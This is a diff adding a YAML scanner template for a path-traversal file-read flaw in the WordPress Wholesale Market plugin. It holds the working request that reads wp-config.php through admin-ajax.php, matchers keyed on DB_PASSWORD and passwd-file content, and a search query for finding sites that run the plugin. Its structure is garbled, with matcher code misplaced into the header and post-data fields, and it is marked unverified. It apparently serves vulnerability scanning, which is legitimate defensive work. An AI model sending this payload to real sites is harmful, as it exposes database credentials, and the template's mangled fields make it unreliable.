@@ -1,0 +1,78 @@
+Id:
+VulnIde: 'vuln-Tss-0087-2'
+Name: 'wordpress-wholesale-market-文件读取漏洞_wordpress-wholesale-market-fileread'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/wp-admin/admin-ajax.php?action=ced_cwsm_csv_import_export_module_download_error_log&tab=ced_cwsm_plugin§ion=ced_cwsm_csv_import_export_module&ced_cwsm_log_download=../../../wp-config.php'
+    Headers: |-
+      matchers: 
+    PostData: |-
+      - type: dsl
+      name: fileupload
+      dsl:
+      - '(status_code==200 && contains(body, "DB_PASSWORD") && contains(header, "wp-config.php"))'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】wordpress-wholesale-market-文件读取漏洞_wordpress-wholesale-market-fileread
+
+  id: wordpress-wholesale-market-fileread
+
+  info:
+  name: wordpress-wholesale-market-fileread
+  author: HackTwo
+  severity: high
+  description: wordpress wholesale market 存在文件读取漏洞。
+  tags: wordpress,fileread
+  metadata:
+  fofa-qeury: body="wp-content/plugins/wholesale-market"
+
+  http:
+  - raw:
+  - | 
+  GET /wp-admin/admin-ajax.php?action=ced_cwsm_csv_import_export_module_download_error_log&tab=ced_cwsm_plugin§ion=ced_cwsm_csv_import_export_module&ced_cwsm_log_download=../../../wp-config.php HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 
+
+  matchers: 
+  - type: dsl
+  name: fileupload
+  dsl:
+  - '(status_code==200 && contains(body, "DB_PASSWORD") && contains(header, "wp-config.php"))'
+
+
+
+
+  wordpress-wholesale-market-文件读取漏洞.yaml
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-2674）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
